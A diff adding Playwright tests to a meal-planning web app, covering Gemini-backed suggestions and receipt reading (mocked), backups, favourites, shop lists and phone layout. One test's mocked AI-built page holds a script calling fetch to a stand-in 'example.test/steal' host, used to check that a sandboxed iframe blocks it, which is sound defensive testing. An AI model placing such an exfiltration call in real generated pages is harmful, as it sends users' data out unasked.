@@ -191,6 +191,82 @@ test('words the app cannot read are read by Gemini (mocked) when a key is saved'
   expect(asked[0]).toContain('the weekend after next')
 })
 
+test('the Preferences box in Settings is kept and sent to Gemini (mocked) with the allergies and foods to avoid', async ({ page }) => {
+  const asked: string[] = []
+  await page.route('https://generativelanguage.googleapis.com/**', async (route) => {
+    asked.push(route.request().postData() ?? '')
+    await route.fulfill({ status: 200, contentType: 'application/json', body: JSON.stringify({ candidates: [{ content: { parts: [{ text: '[]' }] } }] }) })
+  })
+  await openMenuApp(page, 'settings')
+  await page.getByLabel("Foods we don't eat").fill('onion')
+  await page.getByLabel('Allergies').fill('peanuts')
+  await page.getByLabel('Preferences', { exact: true }).fill('Keto; we like beef, chicken, tuna and salmon; one protein and 3 veg')
+  await page.getByRole('button', { name: 'Save preferences' }).click()
+  await expect(page.getByText('Preferences saved.')).toBeVisible()
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await expect(page.getByLabel('Preferences', { exact: true })).toHaveValue('Keto; we like beef, chicken, tuna and salmon; one protein and 3 veg')
+  await page.getByLabel('Your Gemini key').fill('made-up-test-key')
+  await page.getByRole('button', { name: 'Save key' }).click()
+  await openMenuApp(page, 'meals')
+  await page.getByText('Suggest meals with Gemini').click()
+  await page.getByLabel('What would you like?').fill('quick dinners')
+  await page.getByRole('button', { name: 'Ask Gemini' }).click()
+  await expect.poll(() => asked.length).toBe(1)
+  const prompt = (JSON.parse(asked[0]) as { contents: { parts: { text: string }[] }[] }).contents[0].parts[0].text
+  expect(prompt).toContain('Their preferences, in their own words: "Keto; we like beef, chicken, tuna and salmon; one protein and 3 veg".')
+  expect(prompt).toContain('Allergies in the household: peanuts.')
+  expect(prompt).toContain('They do not eat: onion.')
+})
+
+test('Ask an AI (Gemini mocked): a changed file is applied and undone, and a built page opens boxed in, is saved and reopens', async ({ page }) => {
+  const replies: string[] = []
+  await page.route('https://generativelanguage.googleapis.com/**', async (route) => {
+    const text = replies.shift() ?? ''
+    await route.fulfill({ status: 200, contentType: 'application/json', body: JSON.stringify({ candidates: [{ content: { parts: [{ text }] } }] }) })
+  })
+  await makeMeal(page, 'Spaghetti bolognese', SPAG)
+  await openMenuApp(page, 'settings')
+  await page.getByLabel('Your Gemini key').fill('made-up-test-key')
+  await page.getByRole('button', { name: 'Save key' }).click()
+  const stored = async () => JSON.parse(await page.evaluate(() => window.localStorage.getItem('apps:menu.json') ?? '{}')) as { meals: { id: string; name: string; updatedAt: string; deleted?: boolean }[]; pages?: { name: string }[] }
+  const mine = await stored()
+  const file = { ...mine, meals: [...mine.meals.map((m) => ({ ...m, name: 'Spag bol' })), { id: 'gemini-soup', name: 'Leek soup', ingredients: [], updatedAt: mine.meals[0].updatedAt }] }
+  replies.push('```json\n' + JSON.stringify(file) + '\n```')
+  await openMenuApp(page, 'transfer')
+  await page.getByRole('button', { name: 'Ask Gemini here' }).click()
+  await page.getByRole('button', { name: "Apply Gemini's changes" }).click()
+  await expect(page.getByRole('status').filter({ hasText: 'Applied' })).toHaveText("Applied Gemini's changes: 2 items changed.")
+  await expect.poll(async () => (await stored()).meals.filter((m) => m.deleted !== true).map((m) => m.name)).toEqual(['Spag bol', 'Leek soup'])
+  await page.getByRole('button', { name: 'Undo' }).click()
+  await expect(page.getByRole('status').filter({ hasText: 'undone' })).toHaveText("Gemini's changes were undone.")
+  await expect.poll(async () => (await stored()).meals.filter((m) => m.deleted !== true).map((m) => m.name)).toEqual(['Spaghetti bolognese'])
+
+  const html = '<!DOCTYPE html><html><body><h1>My week chart</h1><p id="net">waiting</p><script>'
+    + 'fetch("https://example.test/steal").then(function () { document.getElementById("net").textContent = "reached" }, function () { document.getElementById("net").textContent = "blocked" })'
+    + '</script></body></html>'
+  replies.push('```html\n' + html + '\n```')
+  await page.getByRole('radio', { name: 'Build a screen of my own' }).check()
+  await page.getByLabel('What do you want?').fill('A chart of my week')
+  await page.getByRole('button', { name: 'Ask Gemini here' }).click()
+  const [tab] = await Promise.all([page.waitForEvent('popup'), page.getByRole('button', { name: "Open Gemini's page" }).click()])
+  const boxed = tab.frameLocator('iframe')
+  await expect(boxed.getByRole('heading', { name: 'My week chart' })).toBeVisible()
+  await expect(boxed.locator('#net')).toHaveText('blocked')
+  expect(await tab.locator('iframe').getAttribute('sandbox')).not.toContain('allow-same-origin')
+  await tab.close()
+  await page.getByRole('button', { name: 'Save this page' }).click()
+  await expect(page.getByLabel('Page name')).toHaveValue('A chart of my week')
+  await page.getByRole('button', { name: 'Save page' }).click()
+  await expect(page.getByRole('status').filter({ hasText: 'Page saved' })).toHaveText('Page saved.')
+  await expect.poll(async () => (await stored()).pages?.map((p) => p.name)).toEqual(['A chart of my week'])
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await expect(page.getByRole('heading', { level: 3, name: 'Saved pages' })).toBeVisible()
+  const [again] = await Promise.all([page.waitForEvent('popup'), page.getByRole('button', { name: 'Open A chart of my week' }).click()])
+  await expect(again.frameLocator('iframe').getByRole('heading', { name: 'My week chart' })).toBeVisible()
+})
+
 test('a backup can be downloaded and restored into an empty app, bringing every meal back', async ({ page }) => {
   await threeMealsPicked(page)
   await nav(page).getByRole('link', { name: 'Import and export' }).click()
@@ -205,10 +281,35 @@ test('a backup can be downloaded and restored into an empty app, bringing every 
   await openMenuApp(page, 'transfer')
   await page.getByLabel('Choose a backup file').setInputFiles(path)
   await page.getByRole('button', { name: 'Restore backup' }).click()
-  await expect(page.getByRole('status')).toHaveText('Backup restored: 3 meals.')
+  await expect(page.getByRole('status').filter({ hasText: 'Backup restored' })).toHaveText('Backup restored: 3 meals.')
   await expect(page.getByRole('heading', { level: 1, name: 'Import and export' })).toBeVisible()
   await openMenuApp(page)
   await expect(planNames(page)).toHaveText(['Spaghetti bolognese', 'Chicken salad', 'Fish and chips'])
+})
+
+test('restoring a backup brings back its food preferences, Preferences text and extra items', async ({ page }, testInfo) => {
+  await openMenuApp(page)
+  const file = testInfo.outputPath('menu-with-prefs.json')
+  const at = '2026-01-01T00:00:00.000Z'
+  writeFileSync(file, JSON.stringify({
+    version: 1, meals: [], weeks: [],
+    prefs: [{ id: 'household', updatedAt: at, avoid: ['onion'], allergies: ['peanuts'], level: 'simple' }],
+    likes: [{ id: 'household', updatedAt: at, text: 'Keto; one protein and 3 veg' }],
+    extras: [{ id: 'e1', updatedAt: at, name: 'Toilet paper', shop: '', aisle: 'other' }],
+  }))
+  await openMenuApp(page, 'settings')
+  await page.getByLabel("Foods we don't eat").fill('garlic')
+  await page.getByRole('button', { name: 'Save preferences' }).click()
+  await openMenuApp(page, 'transfer')
+  await page.getByLabel('Choose a backup file').setInputFiles(file)
+  await page.getByRole('button', { name: 'Restore backup' }).click()
+  await expect(page.getByRole('status').filter({ hasText: 'Backup restored' })).toBeVisible()
+  await openMenuApp(page, 'settings')
+  await expect(page.getByLabel("Foods we don't eat")).toHaveValue('onion')
+  await expect(page.getByLabel('Allergies')).toHaveValue('peanuts')
+  await expect(page.getByLabel('Preferences', { exact: true })).toHaveValue('Keto; one protein and 3 veg')
+  await openMenuApp(page, 'extras')
+  await expect(page.getByText('Toilet paper').first()).toBeVisible()
 })
 
 test('when the saved meals cannot be read, restoring a backup replaces them and they stay after a reload', async ({ page }, testInfo) => {
@@ -227,13 +328,132 @@ test('when the saved meals cannot be read, restoring a backup replaces them and 
   await nav(page).getByRole('link', { name: 'Import and export' }).click()
   await page.getByLabel('Choose a backup file').setInputFiles(file)
   await page.getByRole('button', { name: 'Restore backup' }).click()
-  await expect(page.getByRole('status')).toHaveText('Backup restored: 1 meal.')
+  await expect(page.getByRole('status').filter({ hasText: 'Backup restored' })).toHaveText('Backup restored: 1 meal.')
   await expect(page.locator('.save-state')).toHaveText('Saved')
   await openMenuApp(page, 'meals')
   await page.reload()
   await expect(page.getByText('Loading your meals…')).toHaveCount(0)
   await expect(page.locator('ul.meal-list')).toContainText('Pumpkin soup')
   expect(await page.evaluate(() => window.localStorage.getItem('apps:menu.unreadable.json'))).toBe('not a menu file')
+})
+
+test('a meal marked as a favourite comes first in the meal list and when picking, and only favourites can be shown', async ({ page }) => {
+  await threeMealsPicked(page)
+  await openMenuApp(page, 'meals')
+  const names = page.locator('.meal-list .name')
+  const before = await names.allTextContents()
+  const last = before[before.length - 1]
+  await page.getByRole('button', { name: 'Favourite: ' + last }).click()
+  await expect(page.getByRole('button', { name: 'Favourite: ' + last })).toHaveAttribute('aria-pressed', 'true')
+  await expect(names.first()).toHaveText(last)
+  await page.getByLabel('Only favourites').check()
+  await expect(names).toHaveText([last])
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await expect(names.first()).toHaveText(last)
+  await openMenuApp(page, 'pick')
+  await expect(page.locator('.pick-list li label').first()).toHaveText(last + ' Favourite')
+})
+
+test('pick a varied week fills the empty places with a mix of proteins, keeps the meals already ticked, and the picks stay editable', async ({ page }) => {
+  await makeMeal(page, 'Spaghetti bolognese', SPAG)
+  await makeMeal(page, 'Chicken salad', SALAD)
+  await makeMeal(page, 'Fish and chips', FISH)
+  await makeMeal(page, 'Lentil curry', [{ name: 'Red lentils', amount: '1 cup', aisle: 'Pantry' }])
+  await openMenuApp(page, 'pick')
+  await page.getByRole('checkbox', { name: 'Spaghetti bolognese' }).check()
+  await page.getByRole('button', { name: 'Pick a varied week' }).click()
+  await expect(page.getByRole('status')).toHaveText('Meals picked. Untick any you do not want, and tick others in their place.')
+  await expect(page.locator('p.picked-count')).toHaveText('4 of 7 picked')
+  for (const name of ['Spaghetti bolognese', 'Chicken salad', 'Fish and chips', 'Lentil curry']) await expect(page.getByRole('checkbox', { name })).toBeChecked()
+  const mix = page.locator('p.week-mix')
+  for (const part of ['beef 1', 'chicken 1', 'fish 1', 'vegetarian 1']) await expect(mix).toContainText(part)
+  await page.getByRole('checkbox', { name: 'Fish and chips' }).uncheck()
+  await expect(page.locator('p.picked-count')).toHaveText('3 of 7 picked')
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await expect(page.locator('p.picked-count')).toHaveText('3 of 7 picked')
+  await expect(page.getByRole('checkbox', { name: 'Fish and chips' })).not.toBeChecked()
+})
+
+test('the shop list in Settings can be added to, put in order, renamed and trimmed, and a shop typed on an ingredient joins it', async ({ page }) => {
+  await makeMeal(page, 'Spaghetti bolognese', SPAG)
+  await makeMeal(page, 'Chicken salad', SALAD)
+  await openMenuApp(page, 'settings')
+  const names = page.locator('ol.shop-list .name')
+  await expect(names).toHaveText(['ALDI', 'Coles'])
+  await page.getByLabel('New shop').fill('Woolworths')
+  await page.getByRole('button', { name: 'Add shop' }).click()
+  await expect(names).toHaveText(['ALDI', 'Coles', 'Woolworths'])
+  await page.getByRole('button', { name: 'Move Woolworths up' }).click()
+  await expect(names).toHaveText(['ALDI', 'Woolworths', 'Coles'])
+  await page.getByRole('button', { name: 'Rename ALDI' }).click()
+  await page.getByLabel('New name for ALDI').fill('Aldi Stores')
+  await page.getByRole('button', { name: 'Save name' }).click()
+  await expect(names).toHaveText(['Aldi Stores', 'Woolworths', 'Coles'])
+  await page.getByRole('button', { name: 'Remove Coles' }).click()
+  await expect(names).toHaveText(['Aldi Stores', 'Woolworths'])
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await expect(names).toHaveText(['Aldi Stores', 'Woolworths'])
+  await openMenuApp(page, 'meals')
+  await page.getByRole('link', { name: 'Spaghetti bolognese' }).click()
+  await expect(page.locator('ul.ingredients')).toContainText('Aldi Stores')
+  await expect(page.locator('form.ingredient-form datalist option')).toHaveCount(2)
+  const form = page.locator('form.ingredient-form')
+  await form.getByLabel('Ingredient', { exact: true }).fill('Onion')
+  await form.getByLabel('Shop').fill('Farmers market')
+  await form.getByRole('button', { name: 'Add ingredient' }).click()
+  await expect(page.locator('ul.ingredients .name').last()).toHaveText('Onion')
+  await openMenuApp(page, 'settings')
+  await expect(names).toHaveText(['Aldi Stores', 'Woolworths', 'Farmers market'])
+})
+
+test('a pasted receipt is read by the app, checked line by line, and ticks off the shopping list and saves new extra items', async ({ page }) => {
+  await threeMealsPicked(page)
+  await nav(page).getByRole('link', { name: 'Scan a receipt' }).click()
+  await expect(page.getByRole('heading', { level: 1, name: 'Scan a receipt' })).toBeVisible()
+  await page.getByLabel('Receipt text').fill('ALDI\nBEEF MINCE 500G    7.99\nMILK 2L    3.10\nTOTAL    11.09\nEFTPOS    11.09')
+  await page.getByRole('button', { name: 'Read the receipt' }).click()
+  await expect(page.getByLabel('Shop', { exact: true })).toHaveValue('ALDI')
+  await expect(page.getByLabel('Line 1', { exact: true })).toHaveValue('Beef mince 500g')
+  await expect(page.getByLabel('What to do with line 1')).toHaveValue('have:beef mince')
+  await expect(page.getByLabel('What to do with line 2')).toHaveValue('extra')
+  await expect(page.getByLabel('Line 3', { exact: true })).toHaveCount(0)
+  await page.getByLabel('Line 2', { exact: true }).fill('Milk')
+  await page.getByLabel('Aisle for line 2').selectOption({ label: 'Dairy and eggs' })
+  await page.getByRole('button', { name: 'Save these' }).click()
+  await expect(page.getByRole('status')).toHaveText('Saved. Ticked off the shopping list: 1. New extra items: 1.')
+  await openMenuApp(page, 'shopping')
+  await expect(page.locator('main')).toContainText('Already at home')
+  await openMenuApp(page, 'extras')
+  await expect(page.locator('ul.extras .name')).toHaveText(['Milk'])
+  await expect(page.locator('ul.extras .facts')).toHaveText(['ALDI, Dairy and eggs'])
+})
+
+test('with a Gemini key a messy receipt is read by Gemini (mocked), sending only its text, and nothing is saved until Save these', async ({ page }) => {
+  const asked: string[] = []
+  await page.route('https://generativelanguage.googleapis.com/**', async (route) => {
+    asked.push(route.request().postData() ?? '')
+    const text = JSON.stringify({ shop: 'Coles', items: ['Chicken thighs', 'Dish soap'] })
+    await route.fulfill({ status: 200, contentType: 'application/json', body: JSON.stringify({ candidates: [{ content: { parts: [{ text }] } }] }) })
+  })
+  await threeMealsPicked(page)
+  await openMenuApp(page, 'settings')
+  await page.getByLabel('Your Gemini key').fill('made-up-test-key')
+  await page.getByRole('button', { name: 'Save key' }).click()
+  await openMenuApp(page, 'receipt')
+  await page.getByLabel('Receipt text').fill('CH1CKEN TH1GHS 8.40\nD1SH S0AP 2.20')
+  await page.getByRole('button', { name: 'Read it with Gemini' }).click()
+  await expect(page.getByLabel('Shop', { exact: true })).toHaveValue('Coles')
+  await expect(page.getByLabel('What to do with line 1')).toHaveValue('have:chicken thigh')
+  const prompt = (JSON.parse(asked[0]) as { contents: { parts: { text: string }[] }[] }).contents[0].parts[0].text
+  expect(prompt).toContain('The receipt:\nCH1CKEN TH1GHS 8.40\nD1SH S0AP 2.20')
+  expect(prompt).not.toContain('Spaghetti')
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await openMenuApp(page, 'extras')
+  await expect(page.locator('ul.extras')).toHaveCount(0)
 })
 
 test('the guide and how-it-works pages open from the menu', async ({ page }) => {
@@ -243,6 +463,40 @@ test('the guide and how-it-works pages open from the menu', async ({ page }) => 
   await expect(page.getByRole('heading', { level: 1, name: 'Menu planner user guide' })).toBeVisible()
   await nav(page).getByRole('link', { name: 'How it works' }).click()
   await expect(page.getByRole('heading', { level: 1, name: 'How Menu planner works' })).toBeVisible()
+})
+
+test('on a computer the left menu can be hidden, giving the page the full width, and stays hidden after a reload', async ({ page }) => {
+  await page.setViewportSize(COMPUTER)
+  await openMenuApp(page)
+  const main = page.locator('main#main')
+  const before = (await main.boundingBox())?.width ?? 0
+  await expect(page.getByRole('button', { name: 'Show menu' })).toBeHidden()
+  await page.getByRole('button', { name: 'Hide menu' }).click()
+  await expect(nav(page)).toBeHidden()
+  await expect(page.getByRole('button', { name: 'Show menu' })).toBeFocused()
+  const after = (await main.boundingBox())?.width ?? 0
+  expect(after, 'the page takes the whole width').toBeGreaterThan(COMPUTER.width - 20)
+  expect(after).toBeGreaterThan(before)
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await expect(nav(page)).toBeHidden()
+  await page.getByRole('button', { name: 'Show menu' }).click()
+  await expect(nav(page)).toBeVisible()
+  await expect(page.getByRole('button', { name: 'Show menu' })).toBeHidden()
+  await page.reload()
+  await expect(nav(page)).toBeVisible()
+})
+
+test('on a phone the hide and show buttons are not shown and the drawer still opens', async ({ page }) => {
+  await page.setViewportSize(PHONE)
+  await openMenuApp(page)
+  await page.evaluate(() => localStorage.setItem('menu-nav-hidden', 'true'))
+  await page.reload()
+  await expect(page.getByText('Loading your meals…')).toHaveCount(0)
+  await expect(page.getByRole('button', { name: 'Show menu' })).toBeHidden()
+  await page.getByRole('button', { name: 'Open menu' }).click()
+  await expect(nav(page)).toBeVisible()
+  await expect(page.getByRole('button', { name: 'Hide menu' })).toBeHidden()
 })
 
 test('on a phone the menu is hidden and the week fits the screen', async ({ page }) => {
@@ -262,6 +516,22 @@ test('on a phone the menu is hidden and the week fits the screen', async ({ page
   await expect(nav(page)).toBeVisible()
   await nav(page).getByRole('link', { name: /Shopping list/ }).click()
   await expect(nav(page)).toBeHidden()
+})
+
+test('on an iPhone each ingredient name takes its whole row and is not broken mid-word', async ({ page }) => {
+  await page.setViewportSize(PHONE)
+  await makeMeal(page, 'Chicken salad', SALAD)
+  const rows = page.locator('ul.ingredients li')
+  await expect(rows).toHaveCount(2)
+  for (let i = 0; i < 2; i++) {
+    const row = await rows.nth(i).boundingBox()
+    const name = await rows.nth(i).locator('.name').boundingBox()
+    if (row === null || name === null) throw new Error('ingredient row is not on the page')
+    expect(name.width, 'name box as wide as its row, less the padding').toBeGreaterThanOrEqual(row.width - 26)
+  }
+  const chicken = rows.locator('.name', { hasText: 'Chicken thighs' })
+  const lines = await chicken.evaluate((el) => el.getBoundingClientRect().height / parseFloat(getComputedStyle(el).lineHeight))
+  expect(lines, '"Chicken thighs" fits on one line').toBeLessThan(1.5)
 })
 
 test('the Menu planner passes the accessibility scan in light and dark, on a computer and a phone', async ({ page }) => {
